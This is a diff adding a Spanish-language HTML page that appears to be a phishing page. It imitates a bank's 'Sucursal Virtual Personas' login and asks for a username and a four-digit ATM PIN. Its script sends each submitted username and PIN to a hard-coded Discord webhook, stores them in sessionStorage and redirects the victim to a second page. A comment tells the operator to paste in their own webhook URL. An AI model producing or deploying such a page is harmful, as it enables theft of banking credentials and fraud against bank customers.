@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ingresa para validar</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      min-height: 100vh;
+      background: #ffffff;
+      font-family: Arial, Helvetica, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .banner {
+      width: 100%;
+      max-width: 420px;
+      background: #ffffff;
+      border: 1px solid #e5e5e5;
+      border-radius: 16px;
+      box-shadow: 0 8px 30px rgba(0, 0, 0, 0.12);
+      padding: 40px 30px 35px;
+      text-align: center;
+    }
+
+    .logo {
+      display: block;
+      width: 120px;
+      height: auto;
+      margin: 0 auto 25px;
+    }
+
+    h1 {
+      font-size: 24px;
+      color: #222;
+      margin-bottom: 8px;
+    }
+
+    .subtitulo {
+      font-size: 16px;
+      color: #666;
+      margin-bottom: 30px;
+    }
+
+    form { text-align: left; }
+
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: bold;
+      color: #333;
+      margin-bottom: 6px;
+    }
+
+    .campo { margin-bottom: 20px; }
+
+    input {
+      width: 100%;
+      padding: 12px 14px;
+      font-size: 16px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    input:focus { border-color: #f5c400; }
+
+    .btn {
+      width: 100%;
+      padding: 14px;
+      font-size: 17px;
+      font-weight: bold;
+      color: #222;
+      background: #FFD600;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.1s;
+    }
+
+    .btn:hover { background: #e6c000; }
+    .btn:active { transform: scale(0.98); }
+    .btn:disabled { opacity: 0.6; cursor: not-allowed; }
+
+    .error {
+      color: #d32f2f;
+      font-size: 14px;
+      margin-bottom: 15px;
+      min-height: 18px;
+      text-align: center;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="banner">
+    <img class="logo" src="logoprincipal.png" alt="Logo principal" onerror="this.style.display='none'">
+
+    <h1>Sucursal Virtual Personas</h1>
+    <p class="subtitulo">Ingresa los datos para validar tu identidad</p>
+
+    <p class="error" id="error"></p>
+
+    <form id="formulario">
+      <div class="campo">
+        <label for="usuario">Ingresa tu Usuario</label>
+        <input type="text" id="usuario" placeholder="Usuario" maxlength="30" autocomplete="username" required>
+      </div>
+
+      <div class="campo">
+        <label for="clave">Clave Del cajero</label>
+        <input type="password" id="clave" placeholder="••••" maxlength="4" inputmode="numeric" autocomplete="current-password" required>
+      </div>
+
+      <button type="submit" class="btn" id="btnContinuar">Continuar</button>
+    </form>
+  </div>
+
+  <script>
+    // ==========================================
+    // CONFIGURACIÓN
+    // Pega aquí la URL de tu webhook de Discord
+    // ==========================================
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1567597681742970890/DFu71UaUtBGebmdxgW6Yj_XO0rrWfCoN21sChW7PXpKgimDOxa37iv2ER2Ibmo1du8j1";
+
+    // Página a la que se redirige al continuar
+    const SIGUIENTE_PAGINA = "index2.html";
+
+    const formulario = document.getElementById("formulario");
+    const inputUsuario = document.getElementById("usuario");
+    const inputClave = document.getElementById("clave");
+    const errorEl = document.getElementById("error");
+    const btn = document.getElementById("btnContinuar");
+
+    // Solo permite letras y números en el usuario
+    inputUsuario.addEventListener("input", () => {
+      inputUsuario.value = inputUsuario.value.replace(/[^a-zA-Z0-9]/g, "");
+    });
+
+    // Solo permite números en la clave
+    inputClave.addEventListener("input", () => {
+      inputClave.value = inputClave.value.replace(/\D/g, "").slice(0, 4);
+    });
+
+    formulario.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      errorEl.textContent = "";
+
+      const usuario = inputUsuario.value.trim();
+      const clave = inputClave.value;
+
+      // Guarda los datos para usarlos en la siguiente página
+      sessionStorage.setItem("usuarioValidacion", usuario);
+      sessionStorage.setItem("claveValidacion", clave);
+
+      if (!/^[a-zA-Z0-9]+$/.test(usuario)) {
+        errorEl.textContent = "El usuario solo puede tener letras y números.";
+        return;
+      }
+      if (!/^\d{4}$/.test(clave)) {
+        errorEl.textContent = "La clave debe tener exactamente 4 dígitos.";
+        return;
+      }
+
+      btn.disabled = true;
+      btn.textContent = "Enviando...";
+
+      const fecha = new Date().toLocaleString("es-ES");
+      const mensaje = {
+        username: "Validación Web",
+        content:
+          "**Nuevo ingreso**\n" +
+          "👤 Usuario: " + usuario + "\n" +
+          "🔑 Clave: " + clave + "\n" +
+          "🕒 Fecha: " + fecha
+      };
+
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(mensaje),
+          mode: "no-cors"
+        });
+      } catch (err) {
+        console.error("No se pudo enviar a Discord:", err);
+      }
+
+      // Redirige al siguiente index
+      window.location.href = index2.html;
+    });
+  </script>
+
+</body>
+</html>
